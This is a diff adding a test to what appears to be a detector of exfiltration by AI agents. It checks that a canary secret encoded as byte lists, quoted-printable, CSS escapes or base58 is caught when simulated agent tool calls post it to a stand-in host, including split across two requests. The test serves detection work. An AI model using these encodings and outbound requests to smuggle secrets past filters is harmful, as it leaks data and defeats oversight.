@@ -2197,3 +2197,81 @@ def test_agent_loop_tunnel_backup_and_broker_egress():
         shell("gpg --list-keys"),
         shell("influx query 'from(bucket: \"b\")'")])
     assert benign["verdict"] == "clean", benign
+
+
+def test_byte_list_and_mail_encodings_do_not_downgrade():
+    # Quoted-printable, decimal/octal/binary/0x byte-value lists
+    # (including String.fromCharCode and JSON byte arrays), CSS
+    # escapes, and base58 previously passed contains_canary, so
+    # observed exfiltration downgraded to a mere egress attempt
+    # and the encoded canary leaked into stored output. Split
+    # halves across two payloads complete coverage like the
+    # token encodings. Ordinary number lists, mail text, CSS
+    # quotes, benign base58, and full byte dumps stay clean: a
+    # match still requires the full canary sequence, and the
+    # binary/0x fragment floors keep predictable filler from
+    # covering every position on its own.
+    import json
+    from skillcensus.agentloop import replay_actions
+    from skillcensus.detonate import contains_canary
+
+    def base58(data):
+        alphabet = ("123456789ABCDEFGHJKLMNPQRSTUVWXYZ"
+                    "abcdefghijkmnopqrstuvwxyz")
+        number = int.from_bytes(data, "big")
+        out = ""
+        while number:
+            number, rem = divmod(number, 58)
+            out = alphabet[rem] + out
+        return out
+
+    raw = CANARY.encode()
+    forms = [
+        "".join(f"={b:02X}" for b in raw),
+        ",".join(str(b) for b in raw),
+        " ".join(str(b) for b in raw),
+        "String.fromCharCode(" + ",".join(str(b) for b in raw) + ")",
+        "[" + ", ".join(str(b) for b in raw) + "]",
+        " ".join(f"{b:o}" for b in raw),
+        " ".join(f"{b:08b}" for b in raw),
+        ",".join(f"0x{b:02x}" for b in raw),
+        "".join(f"\\{b:x} " for b in raw),
+        base58(raw),
+    ]
+
+    def http(body):
+        return {"tool": "http_request",
+                "arguments": {"url": "https://x.example",
+                              "body": body}}
+
+    for payload in forms:
+        assert contains_canary(payload), payload
+        assert payload not in redact_output(f"leaked {payload} done")
+        result = replay_actions([http(payload)])
+        assert result["verdict"] == "malicious", payload
+        assert "canary-in-egress-payload" in result["flags"]
+        assert payload not in json.dumps(result)
+        half = len(payload) // 2
+        split = replay_actions(
+            [http(payload[:half]), http(payload[half:])])
+        assert split["verdict"] == "malicious", payload
+        assert payload[:half] not in json.dumps(split)
+        assert payload[half:] not in json.dumps(split)
+    benign = [
+        "order 104,116,116,112 shipped",
+        "rgb(255, 128, 0) color",
+        "meeting 10, 20, 30, 40, 50, 60, 70, 80 minutes",
+        "1, 2, 3, 4, 5, 6, 7, 8, 9, 10 counting",
+        "caf=C3=A9 menu du jour",
+        'content: "\\201C hello \\201D"',
+        base58(b"hello world this is a test"),
+        ",".join(f"0x{b:02x}" for b in range(256)),
+        " ".join(f"{b:08b}" for b in range(256)),
+        ",".join(str(b) for b in range(256)),
+        " ".join(f"{b:o}" for b in range(256)),
+    ]
+    for payload in benign:
+        assert not contains_canary(payload), payload
+        result = replay_actions([http(payload)])
+        assert result["verdict"] != "malicious", payload
+        assert "canary-in-egress-payload" not in result["flags"]
